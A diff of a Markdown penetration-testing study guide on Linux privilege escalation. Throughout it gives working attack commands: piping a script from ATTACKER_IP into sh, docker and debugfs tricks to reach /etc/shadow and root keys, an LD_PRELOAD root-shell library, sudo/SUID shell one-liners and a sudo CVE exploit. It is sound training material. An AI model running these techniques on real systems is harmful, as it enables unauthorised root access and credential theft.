@@ -1,513 +1,375 @@
 # 06a — Privilege Escalation (Linux)
 
-Privilege escalation means moving from a low-privilege shell to root. The process is always the same: **enumerate first, exploit second**. Work the categories top to bottom and feed every finding into GTFOBins or the Phase 2 vector that matches. Spend five minutes enumerating properly and the right vector usually becomes obvious.
+Privilege escalation ("privesc") means going from the low-privilege user your first shell runs as (e.g. `www-data`) to **root**, the all-powerful account (UID 0). The method never changes: **enumerate first, exploit second**. Run the Quick First Pass, note every hit, then open the matching §3 section.
 
-> **Got a Meterpreter session?** Use `run post/multi/recon/local_exploit_suggester`. See [[11-CHEATSHEETS/metasploit_post]]. **Windows target?** See [[06b-PRIVESC-WINDOWS]]. **In a raw or web shell? Stabilise FIRST.** `sudo -l` and `su` need a real TTY — see [[05-POST-EXPLOITATION]]. If `su` returns "Authentication failure" with a password you _know_ is correct, suspect the missing TTY, not the password.
+> **How to use this note**
+> 
+> - **§1 Quick First Pass** — one block to run on every box. Each line is tagged with the §3 section that explains and exploits it.
+> - **§3 Vectors** — one section per technique, always in the same shape: **Check** (command that finds it) → **Vulnerable if** (what the output must show) → **Exploit** → **Gotchas**.
+> - **§4 Situational awareness** — background info about the box; **§5** reference tables; **§6** exam tips.
+> - In Obsidian, open the **Outline** pane (right sidebar) to jump between numbered sections.
+
+> **Before you start**
+> 
+> - **In a raw or web shell? Stabilise FIRST.** `sudo -l` and `su` need a real TTY — see [[post_exploitation]]. If `su` says "Authentication failure" with a password you _know_ is right, suspect the missing TTY, not the password.
+> - **Windows target?** → [[windows]]
+> - **Meterpreter session?** `run post/multi/recon/local_exploit_suggester` → [[metasploit_post]]. ⚠️ **OSCP: Metasploit is one-machine-only** — always know the manual route below.
+
+> **📚 Checklists to keep open** — work through these when your own list runs dry:
+> 
+> - HackTricks — [Linux privesc checklist](https://book.hacktricks.wiki/en/linux-hardening/linux-privilege-escalation-checklist.html)
+> - InternalAllTheThings — [Linux privesc](https://swisskyrepo.github.io/InternalAllTheThings/redteam/escalation/linux-privilege-escalation/) (moved here from PayloadsAllTheThings — old links now point to a "moved" stub)
+> - GTFOBins — [gtfobins.github.io](https://gtfobins.github.io/) (see [[gtfobins]])
+> 
+> Reading a checklist isn't the skill — **knowing what each check means and how to act on it** is. That's what this note is for.
+
+> **Beginner glossary**
+> 
+> - **root / UID 0** — the Linux superuser. `id` showing `uid=0(root)` = you've won.
+> - **Effective UID (euid)** — the identity a running program _acts_ as. SUID binaries run with the file owner's euid.
+> - **SUID bit** — file permission that makes a program run as its **owner** (often root), whoever starts it.
+> - **GTFOBins** — a website listing how normal Linux programs can be abused to get a shell or read/write files.
+> - **Payload** — the commands you make root run for you (e.g. a reverse shell, or copying bash with SUID).
+> - **`rootbash`** — a copy of `/bin/bash` with the SUID bit set by root; running `/tmp/rootbash -p` gives you a root shell.
+> - **TTY** — a real interactive terminal. `sudo`/`su` need one; raw reverse shells don't have it until you stabilise.
 
 ---
 
-## Quick First Pass — run this block immediately
+## 1. Quick First Pass — run this block on every box
 
 ```bash
 # ── TARGET MACHINE ────────────────────────────────────────────
-id                                          # groups: docker/lxd/disk/adm = often instant root
-sudo -l                                     # NOPASSWD? → GTFOBins (sudo filter)
-find / -type f -perm -04000 -ls 2>/dev/null # SUID → GTFOBins (suid filter) / strings triage
-getcap -r / 2>/dev/null                     # capabilities → GTFOBins (capabilities filter)
-cat /etc/crontab; ls -la /etc/cron.d/       # root cron on a writable/missing script?
-systemctl list-timers --all                 # SYSTEMD TIMERS — scheduled jobs NOT in cron
-uname -a                                     # kernel → searchsploit (last resort)
-cat ~/.bash_history 2>/dev/null             # passwords typed as arguments
-ls -la /opt /home /var/www 2>/dev/null      # non-standard scripts / files
+id                                          # §3.1 groups: docker/lxd/disk/adm = often instant root
+sudo -l                                     # §3.2 what may I run with sudo, and AS WHOM?
+sudo -V | head -1                           # §3.2 sudo version → vulnerable sudo (Case 4)
+find / -type f -perm -4000 -ls 2>/dev/null  # §3.3 SUID binaries
+getcap -r / 2>/dev/null                     # §3.4 capabilities
+cat /etc/crontab; ls -la /etc/cron.d/       # §3.5 scheduled jobs (cron)
+systemctl list-timers --all                 # §3.5 scheduled jobs (systemd timers)
+ls -la /etc/passwd /etc/shadow              # §3.6 writable passwd / readable shadow
+cat ~/.bash_history 2>/dev/null             # §3.7 passwords typed into commands
+ls -la /opt /home /var/www 2>/dev/null      # §3.7 configs / non-standard scripts
+cat /etc/exports 2>/dev/null                # §3.8 NFS shares (no_root_squash?)
+uname -a                                    # §3.9 kernel version — LAST resort
 ```
 
-Then work the categories below in order. Kick off the automated tool (linpeas) in the background and do the manual checks while it runs — **don't wait for it**.
+Then start **linpeas** (§2) and work your hits **in §3 order** while it runs — don't wait for it. Groups and sudo are checked first because they're the fastest wins.
 
 ---
 
-## Phase 1 — Enumeration
+## 2. Automated Tools
 
-### Automated Tools (Run First)
+Automated tools give broad coverage fast, but they're **not exhaustive** and miss context. Use them as a lead generator, then confirm by hand.
 
-Run an automated tool at the start for broad coverage fast, then follow up with manual checks — **automated tools are not exhaustive** and miss context-specific findings. Which tool depends on what's on the target.
-
-|Tool|Best For|Requirement|
+|Tool|Best for|Needs|
 |---|---|---|
-|**linpeas**|Most comprehensive — misconfigs, credentials, CVEs, all in one|`bash` (no Python needed)|
-|**LinEnum**|Clean readable report — good when you want structured output|`bash`|
-|**LES (Linux Exploit Suggester)**|Kernel CVE matching only — focused output|`bash`|
-|**lse.sh (Linux Smart Enumeration)**|Adjustable verbosity — start quiet, drill into detail|`bash`|
-|**linuxprivchecker**|Flags issues inline as it finds them|Python|
-|**pspy**|Process monitor — catches scheduled/hidden jobs (see its own section)|none (no root needed)|
-
-> **Which to use:** Start with **linpeas** — it covers the most ground and works with bash alone. Run **LES** separately if you only want kernel-CVE suggestions without the noise. Use **pspy** when something is clearly scheduled but nothing shows in cron.
+|**linpeas**|Most comprehensive — misconfigs, creds, CVEs|`sh`/`bash` only|
+|**LinEnum**|Clean, structured report|`bash`|
+|**LES** (Linux Exploit Suggester)|Kernel CVE matching only|`bash`|
+|**lse.sh** (Linux Smart Enumeration)|Adjustable verbosity (`-l0/1/2`)|`bash`|
+|**pspy**|Live process monitor — catches scheduled/hidden jobs|nothing (no root needed)|
 
 ```bash
 # ── ATTACKER MACHINE — serve the tools ────────────────────────
-python3 -m http.server 80
+python3 -m http.server 8000
 
-# ── TARGET MACHINE — download and run linpeas ─────────────────
-wget http://ATTACKER_IP/linpeas.sh -O /tmp/linpeas.sh && chmod +x /tmp/linpeas.sh
-/tmp/linpeas.sh | tee /tmp/lp.txt          # ALWAYS tee — output won't fit the console
-# or pipe straight from the web (nothing written to disk):
-curl http://ATTACKER_IP/linpeas.sh | sh
-
-# Read it back by section instead of scrolling:
-grep -a -A15 "Cron jobs"  /tmp/lp.txt
-grep -a -iA3 "password"   /tmp/lp.txt
-grep -a -E "95%|99%|NOPASSWD|writable" /tmp/lp.txt
+# ── TARGET MACHINE ────────────────────────────────────────────
+curl -s http://ATTACKER_IP:8000/linpeas.sh | sh | tee /tmp/lp.txt   # nothing written but the log
+/tmp/les.sh                     # kernel CVEs only
+/tmp/lse.sh -l1                 # level 1 (0 = quiet, 2 = verbose)
+/tmp/LinEnum.sh -t              # thorough
 ```
 
-> **linpeas notices that aren't errors:** a line like _"regexes for API keys aren't activated, use -r"_ is a **feature notice**, not a failure — it usually means the scan is nearly done. Ignore it. **Kernel-CVE lists are heuristic** — "version below fixed" ≠ exploitable (could be back-patched, module disabled, wrong arch). Treat kernel findings as a **last resort**.
+> **Getting tools onto the box:** [[file_transfers]]. **Reading linpeas output** (colours, what to grep): [[peas]].
 
-Other tools, briefly:
+> ⚠️ **OSCP — enumeration yes, auto-exploitation no.** linpeas is allowed as an _enumeration_ tool, but OffSec has failed a candidate whose chain relied on a check that linpeas exploited automatically. Treat every linpeas finding as a **lead**, and perform every exploitation step yourself.
+
+---
+
+## 3. Vectors — in priority order
+
+> **The core question for every finding:** _"Does this let me run a command, read a file, or write a file **as root** — and can I actually meet its requirements?"_ If not, it's not a vector — note it and move on.
+
+### 3.1 Dangerous Groups
+
+**Check:** `id` · **Vulnerable if:** you're in `docker`, `lxd`/`lxc`, `disk` or `adm`.
+
+Groups give extra rights to their members. A few groups are effectively root-equivalent because they give access to something root controls (the Docker daemon, the raw disk, the logs).
+
+`id` showing one of these is frequently the whole box.
+
+```bash
+# ── TARGET MACHINE — docker group: mount the host's / into a container ──
+docker images                                    # need an image; any will do
+docker run -v /:/mnt --rm -it alpine chroot /mnt sh    # you're now root on the HOST filesystem
+
+# ── disk group: read the raw block device ─────────────────────
+df -h                                            # find the root device, e.g. /dev/sda1
+debugfs /dev/sda1                                # then at the debugfs prompt:
+#   cat /etc/shadow
+#   cat /root/.ssh/id_rsa
+
+# ── adm group: logs are readable — hunt typed creds ───────────
+grep -riE "pass|pwd|secret" /var/log 2>/dev/null | head -50
+```
+
+> **lxd/lxc group** works on the same idea as docker (privileged container with the host disk mounted), but needs an image imported first (build a small Alpine image on your box, transfer it, `lxc image import`, then `lxc init … -c security.privileged=true` and add the host `/` as a disk device). Follow the HackTricks lxd page step by step — it's a recipe, not something to memorise.
+
+---
+
+### 3.2 Sudo
+
+**Check:** `sudo -l`, `sudo -V` · **Vulnerable if:** a command is listed (especially with `NOPASSWD`), a run-as user other than you is listed, or the sudo version is vulnerable.
+
+`sudo` lets permitted users run specific commands as another user (normally root). The rules live in `/etc/sudoers`; `sudo -l` shows the rules that apply to you. **`NOPASSWD`** means you don't need your password for that command — important, because you often don't know it.
+
+`sudo -l` is the highest-value check on the box after `id`. Three separate things can turn into root (or lateral movement): **what you're allowed to run**, **who you're allowed to run it as**, and **the sudo binary's own version**. Check all three.
 
 ```bash
 # ── TARGET MACHINE ────────────────────────────────────────────
-/tmp/LinEnum.sh -t          # LinEnum, thorough — clean top-to-bottom report
-/tmp/les.sh                 # LES — matches kernel against known CVEs only
-/tmp/lse.sh -l1             # lse.sh — level 1 (quiet=0, verbose=2)
-python3 /tmp/linuxprivchecker.py
+sudo -l              # what can I run, and AS WHOM?
+sudo -V | head -1    # sudo VERSION → Baron Samedit / -u#-1 / sudoedit CVEs below
 ```
 
-### Interpreting linpeas Output — What to Act On
+> **`sudo -l` may itself demand a password.** If you don't have one and there's no `NOPASSWD` entry, this whole branch is closed — don't guess. "Authentication failure" with a password you _know_ is right usually means **no TTY**, not a wrong password → stabilise first ([[post_exploitation]]).
 
-linpeas prints a lot; the skill is separating vectors from noise. It colour-codes by likelihood:
+#### Reading the `sudo -l` output
 
-|Colour|Meaning|Action|
+The run-as spec in parentheses matters as much as the command. **Sudo abuse is not only about becoming root** — an entry for another user is lateral movement.
+
+```
+(root) NOPASSWD: /usr/bin/vim          → run as root
+(ALL)  NOPASSWD: /usr/bin/vim          → run as any user (defaults to root)
+(ALL : ALL) ...                        → any user AND any group
+(user2 : user2) NOPASSWD: /bin/bash    → run AS user2:  sudo -u user2 /bin/bash
+```
+
+|Field|Meaning|Flag to use|
 |---|---|---|
-|**Red background / yellow text**|95–99% a privesc vector|Check this **FIRST** — almost always exploitable|
-|**Red text**|Interesting, likely useful|Investigate|
-|**Yellow / green text**|Informational|Note it, come back if stuck|
+|before the `:`|users you may run **as**|`sudo -u <user> <cmd>`|
+|after the `:`|groups you may run **as**|`sudo -g <group> <cmd>`|
+|`(ALL)` / `(root)`|run as root (default)|`sudo <cmd>`|
 
-The bright red-on-yellow highlights are what linpeas itself rates high-confidence. Start there, then work outward. linpeas also prints CVE numbers next to vulnerable versions — paste those straight into searchsploit.
+> **[FIELD NOTE] A non-root sudo entry is a pivot, not a dead end.** `(svc : svc) NOPASSWD: /bin/bash` → `sudo -u svc /bin/bash`, then re-run `id` / `sudo -l` as that user and keep climbing. Easy to miss if you've trained yourself to only scan for root.
 
-### Turning a Finding Into an Exploit — Decision Process
+#### Case 1 — binary is a GTFOBins "sudo" entry
 
-For each notable finding, ask these in order. A "yes" path is your vector.
-
-**1. Sudo rights (`sudo -l`)**
-
-```
-Is a binary listed?
-  → In GTFOBins under "sudo"? → run the command → root. DONE.
-  → Not listed? → can it read/write files or run other commands? (e.g. sudo to a script you can edit)
-  → NOPASSWD present? → even better, no password needed.
-```
-
-**2. SUID binaries (`find / -perm -u=s`)**
-
-```
-Is there a NON-standard SUID binary? (ignore the default set — see the field note under Filesystem)
-  → Known tool (vim, find, nmap…)? → GTFOBins "suid" → run with -p → root. DONE.
-  → Custom/unknown binary? → run `strings` on it → what program does it call, and HOW?
-        · bare command name (no slash)          → PATH hijack (§5)
-        · a writable file next to the binary     → overwrite that file
-        · a full absolute path you can write     → overwrite it
-        · a full absolute path you CANNOT write  → check args / LD_* / move on
-```
-
-**3. Capabilities (`getcap -r /`)**
-
-```
-Any binary with cap_setuid / cap_dac_override / cap_dac_read_search (and +ep)?
-  → cap_setuid → GTFOBins "capabilities" → root. DONE.
-  → cap_dac_read_search → read any file (e.g. /etc/shadow).
-```
-
-**4. Scheduled jobs — cron AND systemd timers**
-
-```
-Root cron running a script?
-  → Writable script (incl. GROUP-writable)? → append payload → wait → root. DONE.
-  → Script missing / no full path? → drop it in a writable PATH dir → root.
-  → Wildcard with tar/rsync/7z? → wildcard injection (GTFOBins).
-Nothing in cron but something is clearly scheduled?
-  → `systemctl list-timers --all` + pspy → find the real ExecStart script.
-  → Re-executed each tick + writable? → append payload → root.
-  → Long-running daemon? → won't re-read your edit; needs a restart you probably can't force.
-```
-
-**5. Kernel version (linpeas top / LES)**
-
-```
-CVE flagged for the kernel, exposure "probable"/"highly probable"?
-  → Try it — but LAST (after 1–4), kernel exploits can crash the box.
-```
-
-**6. Credentials found (configs, history, DB, process args)**
-
-```
-Password in a config file, history, or process?
-  → Test it against: su root, su <user>, SSH, sudo -l. Reuse is extremely common.
-```
-
-### The Core Question for Any Finding
-
-> **"Does this let me run a command, read a file, or write a file as root — and can I actually satisfy its requirements?"**
-
-A finding is only a vector if you can _act_ on it:
-
-- A SUID binary not in GTFOBins that calls nothing hijackable (and nothing writable) → **not a vector, move on**
-- A root cron job running a script you **can't** write to → **not a vector, move on**
-- A kernel CVE needing `gcc` on a box with no compiler → **compile elsewhere or move on**
-- A world-writable **daemon** script you can't trigger a restart of → **often not a vector, move on**
-
-Don't sink time into a finding you can't action. Work the high-confidence highlights top to bottom and move on the moment a requirement isn't satisfiable.
-
----
-
-### User Enumeration
-
-```bash
-# ── TARGET MACHINE ────────────────────────────────────────────
-
-id                              # ← MOST IMPORTANT. Groups map straight to paths:
-                                #   docker / lxd = instant root · disk = read raw disk
-                                #   adm = read logs · sudo = sudo access
-id <otheruser>
-
-sudo -l                         # what can I run as root? → GTFOBins (sudo filter)
-                                # (ALL) NOPASSWD: /usr/bin/vim → run vim as root
-
-env                             # creds / API keys / writable PATH dirs
-cat ~/.bash_history ~/.zsh_history 2>/dev/null
-cat /home/*/.bash_history 2>/dev/null
-
-cat /etc/passwd                                             # all users
-cat /etc/passwd | grep -vE "nologin|false" | cut -d: -f1    # real (login) users only
-
-cat /etc/shadow 2>/dev/null     # needs root, but always try
-ls -la /home/*/                 # other users' files
-find /home -name id_rsa -o -name ".ssh" 2>/dev/null
-```
-
-> **`id` first, always** — groups tell you instantly what exists. `docker`/`lxd` = instant root, `disk` = read the raw disk (dump `/etc/shadow`), `adm` = read logs. **Credential reuse is the whole game on chain boxes.** Any password you find → try it against `su root`, `su <user>`, SSH, and `sudo -l`. **App-admin ≠ system-root.** A database row or web login with `role=admin` means nothing at the OS level. Keep the two buckets separate. **`sudo -l` with no password available = that path is closed.** Don't guess at passwords.
-
----
-
-### Operating System Enumeration
-
-```bash
-# ── TARGET MACHINE ────────────────────────────────────────────
-
-hostname                        # role hint (DC01, SQL-PROD-01…)
-uname -a; cat /proc/version     # kernel → searchsploit (last resort)
-cat /etc/os-release             # distro / version
-dpkg -l | grep -iE "sudo|php|apache|nginx|mysql"   # vulnerable versions (rpm -qa on RedHat)
-ps aux; ps axjf                 # root processes running scripts (axjf = tree view)
-
-# ── CRON — check ALL locations ────────────────────────────────
-cat /etc/crontab
-ls -la /etc/cron.d/ /etc/cron.hourly/ /etc/cron.daily/ /etc/cron.weekly/
-ls -la /var/spool/cron/crontabs/
-crontab -l
-for f in /etc/cron.d/*; do echo "== $f =="; cat "$f"; done
-
-# ── SYSTEMD TIMERS — scheduled jobs that are NOT in cron ──────
-systemctl list-timers --all
-systemctl cat <unit>.service    # read ExecStart= → the REAL path root runs
-grep -rl 'scriptname' /etc/systemd/ /lib/systemd/ 2>/dev/null
-```
-
-Reading a cron line — `* * * * * root /home/john/backup.sh` — runs `backup.sh` as **root** every minute. Writable script = you control what root executes. Fields are `min hour day month weekday USER COMMAND`.
-
-> **[FIELD NOTE] Empty crontab does NOT mean no scheduled job.** If a file or log updates on a schedule but `/etc/crontab` and `/etc/cron.d/*` are empty, the scheduler is almost certainly a **systemd timer** (or a long-running service). Always run `systemctl list-timers --all` **and** `pspy64`. The unit's `ExecStart=` line gives the exact script path — which may differ from a same-named copy elsewhere, so don't edit the wrong file.
-
----
-
-### Network Enumeration
-
-```bash
-# ── TARGET MACHINE ────────────────────────────────────────────
-
-ip a; ip route                  # extra interfaces = pivot; docker0 = containers present
-ss -tulpn                       # listening ports (netstat -tulpn on older systems)
-                                # services on 127.0.0.1 = your opportunity
-cat /etc/hosts /etc/resolv.conf # internal hostnames / DNS (AD hint → see [[09-ACTIVE-DIRECTORY]])
-arp -a; ip neigh                # recently contacted hosts = pivot candidates
-```
-
-> **Services bound to 127.0.0.1** (DB, redis, admin panel) aren't reachable from outside — but YOU are inside. Default creds and unauth access are common. Port-forward to reach them from your box. See [[08-PIVOTING]].
-
----
-
-### Filesystem Enumeration
-
-```bash
-# ── TARGET MACHINE ────────────────────────────────────────────
-
-# SUID (runs as the file OWNER, usually root) — the top Linux vector
-find / -type f -perm -04000 -ls 2>/dev/null   # -04000 catches SUID+SGID; -ls shows owner
-find / -perm -u=s -type f 2>/dev/null          # shorter, same idea
-# SGID (runs as the file GROUP)
-find / -perm -g=s -type f 2>/dev/null
-
-# CAPABILITIES — invisible to the SUID search, a SEPARATE check
-getcap -r / 2>/dev/null
-
-# WRITABLE things root might run or read (skip pseudo-filesystems)
-find / -writable -type f 2>/dev/null | grep -vE "/proc|/sys|/run|/dev|/tmp"
-find / -writable -type d 2>/dev/null | grep -vE "/proc|/sys|/run|/dev|/tmp"
-
-# SECRETS / interesting files — non-standard scripts live in /opt
-ls -la /opt/ /var/www/html/ /home/
-find / -name "*.conf" -o -name ".env" -o -name "*.bak" 2>/dev/null
-find / -name "config.php" 2>/dev/null | xargs grep -i "pass\|secret" 2>/dev/null
-find / -name "id_rsa" 2>/dev/null
-find / -name "*flag*" -o -name "*TryHackMe*" 2>/dev/null
-
-# recently modified (after your exploit) / large files
-find / -mmin -5 2>/dev/null; find / -size +50M 2>/dev/null
-```
-
-> **[FIELD NOTE] Ignore the DEFAULT SUID/caps set — don't waste time on it.** Standard SUID (safe): `passwd, sudo, su, mount, umount, chsh, chfn, newgrp, gpasswd, fusermount3, ssh-keysign, polkit-agent-helper-1, dbus-daemon-launch-helper`, anything under `/snap/`. (`pkexec` is standard too — but check for **PwnKit / CVE-2021-4034**.) Standard caps (safe): `ping`/`mtr-packet` (`cap_net_raw`), `gst-ptp-helper`, `snap-confine`. **Only investigate non-standard names** in `/home`, `/opt`, `/usr/local/bin`, or a binary you don't recognise — and only `cap_setuid` / `cap_dac_*` with `+ep`.
-
-> **[FIELD NOTE] Group-writable counts.** `-rwxrwxr-- root:devops` is writable by anyone in the `devops` group — check `id`. Don't only grep for `rwxrwxrwx`; a group-writable root script is the actual vector on many boxes and is easy to overlook.
-
-> **[FIELD NOTE] Stock `sessionclean` is NOT a vector.** The Debian/Ubuntu PHP session-cleanup cron uses `find … -exec … \;` / `-delete` safely, with the path taken from php.ini (not attacker-controlled). Only a _modified_ copy is exploitable — don't chase it on sight.
-
-> **General:** always append `2>/dev/null` to `find` (permission-denied errors bury the output), and use `ls -la` not `ls` (dotfiles like `.env`, `.secret.txt` are invisible without `-a`).
-
----
-
-## GTFOBins — the Lookup for Sudo / SUID / Capability Findings
-
-`https://gtfobins.github.io` — the essential reference for privesc via known binaries. For any binary from `sudo -l`, the SUID search, or `getcap`, search its name and click the filter that matches how you found it.
-
-|Filter|Use when the binary came from…|
-|---|---|
-|`sudo`|`sudo -l` output|
-|`suid`|`find … -perm -u=s`|
-|`capabilities`|`getcap -r /`|
-|`file-read`|you can only read files (grab `/etc/shadow`)|
-|`file-write`|you can only write files (add a root user to `/etc/passwd`)|
-|`shell`|the binary can spawn a shell|
-
-**Workflow:** find binary → search its name → click the matching filter → copy the exact command → root.
+Recognised tool? Look it up on GTFOBins under the **sudo** filter ([[gtfobins]]) and run the one-liner.
 
 ```bash
 # ── TARGET MACHINE — common one-liners ────────────────────────
-
-# sudo
 sudo vim -c ':!/bin/bash'
 sudo find . -exec /bin/bash \; -quit
 sudo awk 'BEGIN {system("/bin/bash")}'
-sudo less /etc/passwd            # then type: !bash
+sudo less /etc/passwd            # then type: !bash   (also !sh — works from more/man/pg too)
 sudo env /bin/bash
-
-# SUID (note the -p to preserve euid=root)
-./find . -exec /bin/sh -p \; -quit
-python3 -c 'import os; os.execl("/bin/sh","sh","-p")'
-./env /bin/sh -p
-
-# capabilities (cap_setuid)
-python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
-./vim -c ':py3 import os; os.setuid(0); os.execl("/bin/sh","sh","-c","reset; exec sh")'
-
-# tar wildcard abuse (when a root cron runs `tar *` in a writable dir)
-echo "" > "--checkpoint=1"
-echo "" > "--checkpoint-action=exec=bash shell.sh"
+sudo -u user2 /bin/bash          # run as another user, not root
 ```
 
----
+> **[FIELD NOTE] The allowed ARGUMENTS decide whether the one-liner works.** sudoers often pins args:
+> 
+> ```
+> (root) NOPASSWD: /usr/bin/systemctl status apache2   → args fixed; reach a shell via the pager (long output → less → !sh)
+> (root) NOPASSWD: /usr/bin/vim /var/log/*             → wildcard: your invocation must match the pattern
+> (root) NOPASSWD: /usr/bin/less                        → no args pinned: full GTFOBins freedom
+> ```
+> 
+> Read the exact spec. A trailing `*` is itself a lever; fully-pinned args may close the textbook vector.
 
-## Phase 2 — Exploitation Vectors
+#### Case 2 — sudo to a script/binary you can edit or that reads/writes files
 
-### 1. Sudo Abuse
+A win even when it isn't a textbook GTFOBins entry.
 
 ```bash
 # ── TARGET MACHINE ────────────────────────────────────────────
-sudo -l                          # (ALL) NOPASSWD: /usr/bin/vim
-# → look that binary up in GTFOBins under the "sudo" filter → run it → root
+#   (root) NOPASSWD: /opt/scripts/backup.sh
+ls -la /opt/scripts/backup.sh                    # writable by you or your group?
+printf '#!/bin/bash\n/bin/bash -p\n' > /opt/scripts/backup.sh   # if writable
+sudo /opt/scripts/backup.sh                      # → root
+
+# a binary that only READS/WRITES as root is still a win:
+#   file-read  → sudo <tool> /etc/shadow         (crack offline)
+#   file-write → sudo <tool> ... → add a UID-0 line to /etc/passwd  (see §3.6)
 ```
 
-NOPASSWD = no password needed. Sudo access to a script _you can edit_, or to a binary that reads/writes files, is also a win even if it's not a textbook GTFOBins entry.
+> **[FIELD NOTE] `secure_path` ≠ SUID behaviour.** When a command runs via `sudo`, sudoers' `secure_path` **resets `$PATH`** to a safe default. So the PATH-hijack trick from the SUID triage (Case A) does **not** work against a sudo-run script that calls bare command names — your `/tmp` isn't searched. The sudo-script vector relies on the script being **writable**, or on `env_keep`/`SETENV`, not on PATH.
+
+#### Case 3 — `env_keep` → LD_PRELOAD / LD_LIBRARY_PATH
+
+If `sudo -l` shows `env_keep+=LD_PRELOAD` (or `LD_LIBRARY_PATH`), sudo keeps your variable, so **any** allowed binary loads your library as root before it runs.
+
+```c
+// ── ATTACKER or TARGET — pe.c (constructor form: robust on modern glibc) ──
+#include <stdlib.h>
+#include <unistd.h>
+__attribute__((constructor)) void pwn() {
+    unsetenv("LD_PRELOAD");       // stop the child shell re-loading us
+    setgid(0); setuid(0);
+    system("/bin/bash -p");
+}
+```
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+gcc -fPIC -shared -nostartfiles -o /tmp/pe.so pe.c
+sudo LD_PRELOAD=/tmp/pe.so <any-binary-from-sudo-l>     # e.g. sudo LD_PRELOAD=/tmp/pe.so find
+id                                                       # uid=0(root)
+```
+
+> **Caveats:** LD_PRELOAD only works if the allowed binary is **dynamically linked** (useless vs a static binary). `LD_LIBRARY_PATH` in `env_keep` is the sibling vector — drop a malicious `.so` the binary already links against. The `SETENV` tag in a sudoers rule lets you pass env vars even when they're **not** in `env_keep`.
+
+#### Case 4 — the sudo BINARY itself is vulnerable (no usable entry needed)
+
+Check `sudo -V`. These are sudo-proper CVEs and belong here, not under kernel exploits:
+
+|CVE|Affected sudo|Condition|Result|
+|---|---|---|---|
+|**CVE-2021-3156** "Baron Samedit"|1.8.2–1.8.31p2, 1.9.0–1.9.5p1|**any local user, even with NO sudo rights**|root (heap overflow)|
+|**CVE-2019-14287**|< 1.8.28|sudoers excludes root, e.g. `(ALL, !root)`|`sudo -u#-1 <cmd>` runs as uid 0|
+|**CVE-2023-22809**|1.8.0–1.9.12p1|you have `sudoedit` rights|`EDITOR='vi -- /etc/sudoers'` edits arbitrary root files|
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+# CVE-2019-14287 — the "!root" exclusion that isn't:
+#   sudoers: svc ALL=(ALL, !root) /bin/bash
+sudo -u#-1 /bin/bash            # -1 → uid 0 → root
+
+# CVE-2021-3156 — when sudo -l gives you nothing: grab a public PoC, check arch/libc, READ then run.
+```
+
+> **Baron Samedit is the move when `sudo -l` is empty or password-gated** — it ignores the sudoers policy entirely. Confirm the version first; patched builds (1.8.31p2+, 1.9.5p1+) are not vulnerable.
+
+#### Quick decision flow
+
+```
+sudo -l / sudo -V
+   ├─ binary in GTFOBins "sudo"?          → run it (mind pinned args) → root
+   ├─ run-as a NON-root user? (user:grp)  → sudo -u <user> → pivot, re-enumerate
+   ├─ script/file-tool you can edit/use?  → edit it / read shadow / write passwd → root
+   ├─ env_keep+=LD_PRELOAD|LD_LIBRARY_PATH→ malicious .so → root
+   └─ nothing usable?                     → sudo -V → Baron Samedit / -u#-1 / sudoedit CVE
+```
 
 ---
 
-### 2. SUID Abuse
+### 3.3 SUID Binaries
 
-SUID (Set User ID) — a binary with the SUID bit set runs with the **file owner's** privileges (usually root), no matter who launches it. It shows as `-rwsr-xr-x` in `ls -la` (the `s` sits where the owner's execute `x` would be).
+**Check:** `find / -type f -perm -4000 -ls 2>/dev/null` · **Vulnerable if:** a **non-standard** binary is listed (not in the default set below).
+
+A binary with the SUID bit runs with the **file owner's** privileges (usually root), no matter who launches it. It shows as `-rwsr-xr-x` — the `s` sits where the owner's `x` would be.
 
 ```bash
-# ── TARGET MACHINE — find them ────────────────────────────────
-find / -type f -perm -04000 -ls 2>/dev/null     # -ls shows the owner column
+# ── TARGET MACHINE ────────────────────────────────────────────
+find / -type f -perm -4000 -ls 2>/dev/null
 ```
 
-Exploiting a SUID binary is a four-step triage. Steps 1–2 catch the easy wins; step 3 (`strings`) is what you do for a **custom** binary, and it's the step people skip.
+Exploiting a SUID binary is a four-step triage. Steps 1–2 catch the easy wins; step 3 (`strings`) is what you do for a **custom** binary — and it's the step people skip.
 
 #### Step 1 — Standard binary or custom one?
 
-Ignore the default set (`passwd`, `su`, `mount`, `chsh`… — see the field note under Filesystem). The vector is a **non-standard** SUID binary living in `/home`, `/opt`, `/usr/local/bin`, or any name you don't recognise. Custom names like `welcome`, `backup`, `run`, `greetings`, `admin` are the good red flags.
+Ignore the default set (see _Default SUID / capability set_ below). The vector is a **non-standard** binary in `/home`, `/opt`, `/usr/local/bin`, or any name you don't recognise. Custom names like `welcome`, `backup`, `run`, `admin` are the red flags.
 
 #### Step 2 — Known tool? Go straight to GTFOBins.
 
-If it's a recognised program (vim, find, nmap, cp, nano, python, env…), search it on GTFOBins under the **suid** filter and copy the one-liner. Note the `-p` — it preserves the root euid.
+Recognised program (vim, find, nmap, cp, python, env…)? Search it on GTFOBins under **suid**, copy the one-liner, keep the `-p`.
+
+#### Step 3 — Custom binary? Run `strings` to see what it calls.
+
+A custom SUID binary almost always shells out to another program via `system()` or `exec*()`. `strings` prints the readable text inside the binary — including imported function names and the **command string** it runs. _How_ that command is written decides your exploit.
 
 ```bash
-./find . -exec /bin/sh -p \; -quit
-./vim  -c ':!/bin/sh -p'
-./env  /bin/sh -p
-python3 -c 'import os; os.execl("/bin/sh","sh","-p")'
+strings /home/user/welcome | grep -iE 'system|exec|setuid|/bin|/usr|sh'
 ```
 
-#### Step 3 — Custom/unknown binary? Run `strings` to see what it calls.
+Read two things from the output:
 
-**This is the key step.** A custom SUID binary almost always shells out to another program via `system()` or one of the `exec*()` calls. `strings` prints the human-readable text baked into the binary — including the imported function names and the **command string** it runs. _How_ that command is written decides your entire exploit.
+- **Imports** — `system` (it runs a shell command) and `setuid` (it switches to root _before_ running it — good sign your resulting shell is real root).
+- **The command string** — the name of the program it invokes:
 
-```bash
-strings /home/user/welcome                                   # full dump
-strings /home/user/welcome | grep -iE 'system|exec|setuid|/bin|/usr|sh'   # focus it
-```
-
-Two things to read out of the output:
-
-- **Imports** — `system` (it runs a shell command) and `setuid` (it elevates to root _before_ running that command — a good sign your resulting shell is real root, not a dropped one).
-- **The command string** — the name of the program it invokes. There are three sub-cases, and they map to three different exploits:
-
-|What `strings` shows|How the program is invoked|Your exploit|
+|What `strings` shows|How it's invoked|Your exploit|
 |---|---|---|
